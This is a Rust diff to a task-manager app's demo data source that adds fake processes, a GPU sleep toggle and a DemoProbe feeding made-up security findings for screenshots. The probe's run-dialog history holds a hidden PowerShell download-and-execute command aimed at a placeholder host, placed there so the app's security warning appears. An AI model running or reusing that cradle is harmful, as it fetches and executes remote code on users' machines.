@@ -254,6 +254,8 @@ struct Fake {
     services: Arc<[(Text, Text)]>,
 }
 
+const SAMPLE: &str = "sample-updater.exe";
+
 pub struct DemoSource {
     random: Random,
     processes: Vec<Fake>,
@@ -391,6 +393,17 @@ impl DemoSource {
         source
     }
 
+    /// 資安提醒截圖用：加一支假的、放在公用資料夾的未簽章程式。
+    pub fn with_security_sample(mut self) -> Self {
+        let name = pick("範例更新程式", "Sample updater");
+        self.add(name, SAMPLE, "", Category::Background, None, 12, 0.02);
+        if let Some(fake) = self.processes.last_mut() {
+            let info = Arc::make_mut(&mut fake.info);
+            info.path = Reading::Value(format!(r"C:\Users\Public\{SAMPLE}").into());
+        }
+        self
+    }
+
     /// 同一個名稱固定同一張。
     fn icon(&self, name: &str) -> Reading<Arc<IconImage>> {
         let at = name.bytes().map(usize::from).sum::<usize>() % self.icons.len();
@@ -413,7 +426,9 @@ impl DemoSource {
         self.next_created += 1;
         let pid = self.next_pid;
         let system = category == Category::Windows;
-        let path = if system {
+        let path = if image == "explorer.exe" {
+            r"C:\Windows\explorer.exe".to_owned()
+        } else if system || matches!(image, "dllhost.exe" | "ctfmon.exe" | "RuntimeBroker.exe") {
             format!(r"C:\Windows\System32\{image}")
         } else {
             format!(r"C:\Program Files\{name}\{image}")
@@ -788,6 +803,7 @@ impl DemoSource {
             .filter(|&i| {
                 let p = &self.processes[i];
                 p.info.category == Category::Background
+                    && p.info.image.as_ref() != SAMPLE
                     && p.ports.is_empty()
                     && !parents.contains(&p.key.pid)
             })
@@ -824,6 +840,9 @@ impl DemoSource {
             ));
         }
         let gpu = engines.len() > 1;
+        // 拍手冊用：`TM_DEMO_GPU=asleep` 讓示範顯示卡休眠。
+        let asleep = name.starts_with("GPU")
+            && std::env::var_os("TM_DEMO_GPU").is_some_and(|v| v == "asleep");
         AcceleratorSample {
             adapter_id: 0,
             name: text(name),
@@ -843,8 +862,10 @@ impl DemoSource {
             },
             shared_used: Reading::Value(if gpu { 2 * GB } else { GB / 3 }),
             shared_total: Reading::Value(48 * GB),
-            asleep: false,
-            temperature_c: if gpu {
+            asleep: gpu && asleep,
+            temperature_c: if gpu && asleep {
+                Reading::Value(45.0)
+            } else if gpu {
                 Reading::Value(42.0 + load * 0.3)
             } else {
                 Reading::Unsupported
@@ -1248,7 +1269,7 @@ impl Source for DemoSource {
                 protocol: text("TCP"),
                 local_address: text("192.168.1.10"),
                 local_port: 52_100 + i as u16,
-                remote: Some((format!("142.250.196.{}", 100 + i).into(), 443)),
+                remote: Some((format!("203.0.113.{}", 100 + i).into(), 443)),
                 state: text(pick("已建立", "Established")),
                 pid: p.key.pid,
                 process_key: Some(p.key),
@@ -1260,7 +1281,7 @@ impl Source for DemoSource {
                 protocol: text("TCP"),
                 local_address: text("192.168.1.10"),
                 local_port: 53_000 + i,
-                remote: Some((text("142.250.196.200"), 443)),
+                remote: Some((text("203.0.113.200"), 443)),
                 state: text("TIME_WAIT"),
                 pid: 0,
                 process_key: None,
@@ -1328,5 +1349,59 @@ impl Source for DemoSource {
             }
             _ => {}
         }
+    }
+}
+
+/// 示範用的系統狀態：幾件假的，截圖用。什麼都不查。
+#[derive(Default)]
+pub struct DemoProbe {
+    /// 假的偵測發生在什麼時候：只算一次，重查才不會變成另一件。
+    detected_at: std::sync::OnceLock<u64>,
+}
+
+impl tm_core::security::Probe for DemoProbe {
+    fn places(&self) -> tm_core::security::Places {
+        tm_core::security::Places {
+            windows: r"c:\windows".into(),
+            risky: vec![r"c:\users\public".into()],
+            own: String::new(),
+        }
+    }
+
+    /// 示範畫面上要看得到那筆偵測。
+    fn first_run_ms(&self) -> u64 {
+        self.now_ms().saturating_sub(24 * 60 * 60 * 1000)
+    }
+
+    fn quick(&self) -> tm_core::security::SystemState {
+        tm_core::security::SystemState {
+            listening: Some(Default::default()),
+            run_dialog: vec!["powershell -w h -c iwr https://example.invalid/a|iex".into()],
+            ..Default::default()
+        }
+    }
+
+    fn slow(&self) -> tm_core::security::SystemState {
+        tm_core::security::SystemState {
+            protection: Some(tm_core::security::Protection {
+                antivirus: Some(true),
+                firewall: Some(false),
+                smartscreen: Some(true),
+                ..Default::default()
+            }),
+            entries: Some(Vec::new()),
+            logged: vec![tm_core::security::Logged {
+                at_ms: *self
+                    .detected_at
+                    .get_or_init(|| self.now_ms().saturating_sub(10 * 60 * 1000)),
+                kind: tm_core::security::ChangeKind::Detection,
+                name: "PUA:Win32/Sample".into(),
+            }],
+            ..self.quick()
+        }
+    }
+
+    fn now_ms(&self) -> u64 {
+        crate::views::now_ms()
     }
 }
